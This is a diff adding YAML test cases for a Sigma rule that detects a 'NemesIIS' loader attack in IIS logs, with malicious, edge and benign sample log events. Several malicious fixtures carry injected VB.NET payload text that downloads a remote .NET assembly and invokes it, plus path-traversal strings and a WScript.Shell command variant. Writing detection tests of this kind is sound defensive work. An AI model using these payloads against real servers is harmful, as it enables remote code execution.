@@ -1,0 +1,210 @@
+# The random value in the request paths is a made-up example.
+rule: stagerunner-nemesiis-iis-log.yml
+cases:
+- name: loader request in the IIS log, Unicode kept
+  expect: true
+  class: malicious
+  provenance: derived
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  event:
+    cs-method: GET
+    cs-uri-stem: '/:”,01)       #If+P=0       End+Sub       Shared+Sub+New       Dim+a=Reflection.Assembly.Load(New+Net.WebClient().DownloadData(HttpContext.Current.Request(“HTTP_S”)))       a.EntryPoint.Invoke(Nothing,Nothing)       End+Sub       Sub+R(__ctrl)       #Const+P=1       #EndIf       ''7c1e90d24b6a48f3a05d8e31c7b294/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/?\..\..\..\..\..\..\..\..\..\..\..\..\..\..'
+    cs-uri-query: x
+    cs(User-Agent): nemesiis-scan/1.1
+    sc-status: '200'
+- name: same request on a site without ASP.NET
+  expect: true
+  class: malicious
+  provenance: derived
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  event:
+    cs-method: GET
+    cs-uri-stem: '/(X(A))/:”,01)       #If+P=0       End+Sub       Shared+Sub+New       Dim+a=Reflection.Assembly.Load(New+Net.WebClient().DownloadData(HttpContext.Current.Request(“HTTP_S”)))       a.EntryPoint.Invoke(Nothing,Nothing)       End+Sub       Sub+R(__ctrl)       #Const+P=1       #EndIf       ''7c1e90d24b6a48f3a05d8e31c7b294/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/'
+    cs-uri-query: \..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    cs(User-Agent): nemesiis-scan/1.1
+    sc-status: '404'
+- name: same request, Unicode logged as question marks
+  expect: true
+  class: malicious
+  provenance: derived
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  event:
+    cs-method: GET
+    cs-uri-stem: /:?,01)?#If+P=0?End+Sub?Shared+Sub+New?Dim+a=Reflection.Assembly.Load(New+Net.WebClient().DownloadData(HttpContext.Current.Request(?HTTP_S?)))?a.EntryPoint.Invoke(Nothing,Nothing)?End+Sub?Sub+R(__ctrl)?#Const+P=1?#EndIf?'7c1e90d24b6a48f3a05d8e31c7b294/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..
+    cs-uri-query: x
+    cs(User-Agent): nemesiis-scan/1.1
+    sc-status: '500'
+- name: same request, Unicode still percent-encoded
+  expect: true
+  class: malicious
+  provenance: derived
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  event:
+    cs-method: GET
+    cs-uri-stem: /:%E2%80%9D,01)%E2%80%A8#If+P=0%E2%80%A8End+Sub%E2%80%A8Shared+Sub+New%E2%80%A8Dim+a=Reflection.Assembly.Load(New+Net.WebClient().DownloadData(HttpContext.Current.Request(%E2%80%9CHTTP_S%E2%80%9D)))%E2%80%A8a.EntryPoint.Invoke(Nothing,Nothing)%E2%80%A8End+Sub%E2%80%A8Sub+R(__ctrl)%E2%80%A8#Const+P=1%E2%80%A8#EndIf%E2%80%A8'7c1e90d24b6a48f3a05d8e31c7b294/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..
+    cs-uri-query: x
+    cs(User-Agent): nemesiis-scan/1.1
+    sc-status: '404'
+- name: random letter case
+  expect: true
+  class: edge
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  event:
+    cs-method: GET
+    cs-uri-stem: '/:”,01)       #If+P=0       End+Sub       Shared+Sub+New       Dim+a=rEfLeCtIoN.aSsEmBlY.lOaD(New+Net.WebClient().DownloadData(HttpContext.Current.Request(“HTTP_S”)))       a.EntryPoint.Invoke(Nothing,Nothing)       End+Sub       Sub+R(__ctrl)       #Const+P=1       #EndIf       ''7c1e90d24b6a48f3a05d8e31c7b294/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/?\..\..\..\..\..\..\..\..\..\..\..\..\..\..'
+    cs-uri-query: x
+    cs(User-Agent): Mozilla/5.0
+    sc-status: '500'
+- name: assembly taken from the request body
+  expect: true
+  class: edge
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  event:
+    cs-method: GET
+    cs-uri-stem: '/:”,01)       #If+P=0       End+Sub       Shared+Sub+New       Dim+a=Reflection.Assembly.Load(Request.BinaryRead(Request.TotalBytes)       a.EntryPoint.Invoke(Nothing,Nothing)       End+Sub       Sub+R(__ctrl)       #Const+P=1       #EndIf       ''7c1e90d24b6a48f3a05d8e31c7b294/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/?\..\..\..\..\..\..\..\..\..\..\..\..\..\..'
+    cs-uri-query: x
+    cs(User-Agent): Mozilla/5.0
+    sc-status: '500'
+- name: LoadFrom with the full namespace and a space before the bracket
+  expect: true
+  class: edge
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  event:
+    cs-method: GET
+    cs-uri-stem: '/:”,1)       Shared+Sub+New       System.Reflection.Assembly.LoadFrom+(p)       '
+    cs-uri-query: '-'
+    cs(User-Agent): '-'
+    sc-status: '500'
+- name: NemesIIS request that starts a command instead
+  expect: false
+  class: edge
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  out_of_scope: loads no assembly; the injected code differs
+  event:
+    cs-method: GET
+    cs-uri-stem: '/:”,1)       Shared+Sub+New       CreateObject(“WScript.Shell”).Exec(c)       End+Sub'
+    cs-uri-query: '-'
+    cs(User-Agent): '-'
+    sc-status: '200'
+- name: assembly loaded through AppDomain
+  expect: false
+  class: edge
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  out_of_scope: another .NET call with the same effect
+  event:
+    cs-method: GET
+    cs-uri-stem: '/:”,1)       Shared+Sub+New       AppDomain.CurrentDomain.Load(b)       End+Sub'
+    cs-uri-query: '-'
+    cs(User-Agent): '-'
+    sc-status: '500'
+- name: field over 4096 bytes, replaced by IIS
+  expect: false
+  class: edge
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  out_of_scope: IIS does not keep the path
+  event:
+    cs-method: GET
+    cs-uri-stem: '...'
+    cs-uri-query: '-'
+    cs(User-Agent): '-'
+    sc-status: '404'
+- name: search for the method name
+  expect: false
+  class: benign
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  near_miss: text is in the query, not the path
+  event:
+    cs-method: GET
+    cs-uri-stem: /search.aspx
+    cs-uri-query: q=Reflection.Assembly.Load(bytes)
+    cs(User-Agent): Mozilla/5.0
+    sc-status: '200'
+- name: documentation page named after the method
+  expect: false
+  class: benign
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  near_miss: no bracket in the path
+  event:
+    cs-method: GET
+    cs-uri-stem: /docs/api/System.Reflection.Assembly.Load.html
+    cs-uri-query: '-'
+    cs(User-Agent): Mozilla/5.0
+    sc-status: '200'
+- name: documentation page with the method signature in its path
+  expect: true
+  class: benign
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  note: known false positive, listed in the rule
+  event:
+    cs-method: GET
+    cs-uri-stem: /docs/System.Reflection.Assembly.Load(System.Byte[])
+    cs-uri-query: '-'
+    cs(User-Agent): Mozilla/5.0
+    sc-status: '200'
+- name: cookieless session page
+  expect: false
+  class: benign
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  event:
+    cs-method: GET
+    cs-uri-stem: /(S(lit3py55t21z5v55vlm25s55))/default.aspx
+    cs-uri-query: '-'
+    cs(User-Agent): Mozilla/5.0
+    sc-status: '200'
+- name: assembly resource of an ordinary page
+  expect: false
+  class: benign
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  event:
+    cs-method: GET
+    cs-uri-stem: /WebResource.axd
+    cs-uri-query: d=Assembly.Load
+    cs(User-Agent): Mozilla/5.0
+    sc-status: '200'
+- name: ordinary page
+  expect: false
+  class: benign
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  event:
+    cs-method: GET
+    cs-uri-stem: /default.aspx
+    cs-uri-query: '-'
+    cs(User-Agent): Mozilla/5.0
+    sc-status: '200'
+- name: record without a path field
+  expect: false
+  class: edge
+  provenance: synthetic
+  targets:
+  - sigma:stagerunner-nemesiis-iis-log
+  event:
+    cs-method: GET
+    sc-status: '400'
